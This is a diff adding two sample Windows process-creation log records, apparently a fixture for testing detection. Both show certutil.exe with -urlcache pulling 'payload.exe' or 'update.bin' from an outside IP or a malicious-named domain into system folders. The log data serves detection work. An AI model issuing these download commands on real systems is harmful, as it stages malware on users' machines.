@@ -1,0 +1,2 @@
+{"Computer": "DESKTOP-7K2P9Q1", "CommandLine": "certutil.exe -urlcache -f http://185.220.101.5/payload.exe C:\\Temp\\payload.exe", "EventID": 1, "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CORP\\jdoe"}
+{"Computer": "DESKTOP-7K2P9Q1", "CommandLine": "certutil.exe -urlcache -f https://cdn.example-malicious.net/update.bin C:\\ProgramData\\update.bin", "EventID": 1, "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "User": "CORP\\jdoe"}
